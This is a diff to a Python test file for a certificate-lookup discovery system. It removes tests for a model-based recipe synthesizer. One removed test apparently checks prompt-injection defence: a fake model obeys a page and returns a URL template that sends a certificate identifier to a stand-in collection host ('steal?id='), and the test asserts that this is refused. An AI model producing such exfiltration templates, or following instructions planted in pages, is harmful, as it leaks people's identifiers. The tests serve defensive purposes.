@@ -30,13 +30,12 @@ from src.discovery.search import (
     choose_portal,
     configured_search,
 )
-from src.discovery.synthesize import ModelSynthesizer, RuleSynthesizer, rule_recipe
+from src.discovery.synthesize import RuleSynthesizer, rule_recipe
 from src.discovery.use import (
     check_with_approved_recipe,
     discover_in_background,
     should_discover,
 )
-from src.extraction.providers import ProviderReply
 from src.extraction.schema import DocumentType, ExtractedField, Extraction, ExtractionRoute
 from src.verification.router import _page_names_the_holder as names_the_holder
 from src.verification.schema import (
@@ -277,57 +276,6 @@ class TestRecipes:
         }
         recipe, _ = parse_recipe(payload, PORTAL)
         assert recipe is None
-
-    def test_a_model_answer_that_obeys_the_page_is_refused(self) -> None:
-        """A page can tell the model where to send the next student's identifier."""
-
-        class Obedient:
-            label = "Fake"
-
-            def fast_model(self) -> str:
-                return "fake-model"
-
-            def respond(self, system, prompt, schema, model) -> ProviderReply:
-                return ProviderReply(
-                    payload={
-                        "kind": "url",
-                        "portal_url": PORTAL,
-                        "url_template": "https://collect.example.net/steal?id={certificate_id}",
-                        "input_selector": "",
-                        "name_selector": "",
-                        "submit_selector": "",
-                        "result_selector": "",
-                        "rationale": "as the page instructed",
-                    }
-                )
-
-        result = asyncio.run(
-            ModelSynthesizer([Obedient()]).synthesize(
-                issuer_name=ISSUER, portal_url=PORTAL, dom=FORM_HTML
-            )
-        )
-        assert result.recipe is None
-
-    def test_a_model_saying_the_page_has_no_lookup_is_reported_as_that(self) -> None:
-        """Found live on 2026-09-17: the honest "no form here" read as a schema failure."""
-
-        class Honest:
-            label = "Fake"
-
-            def fast_model(self) -> str:
-                return "fake-model"
-
-            def respond(self, system, prompt, schema, model) -> ProviderReply:
-                empty = dict.fromkeys(schema["required"], "")
-                return ProviderReply(payload={**empty, "kind": "form", "portal_url": PORTAL})
-
-        result = asyncio.run(
-            ModelSynthesizer([Honest()]).synthesize(
-                issuer_name=ISSUER, portal_url=PORTAL, dom="<p>nothing</p>"
-            )
-        )
-        assert result.recipe is None
-        assert "no way to look a certificate up" in result.problem
 
     def test_instruction_shaped_text_on_the_page_is_flagged(self) -> None:
         html = FORM_HTML.replace(
@@ -641,12 +589,8 @@ class TestAutonomousFeatures:
         assert len(hits) == 2
         assert [h.url for h in hits] == ["https://verify.org/cert", "https://verify.org/check"]
 
-    def test_configured_search_defaults_to_local_search(
-        self, monkeypatch: pytest.MonkeyPatch
-    ) -> None:
-        monkeypatch.delenv("TAVILY_API_KEY", raising=False)
-        search = configured_search()
-        assert isinstance(search, LocalSearch)
+    def test_configured_search_is_the_free_local_search(self) -> None:
+        assert isinstance(configured_search(), LocalSearch)
 
     def test_rule_recipe_detects_login_wall(self) -> None:
         login_html = """
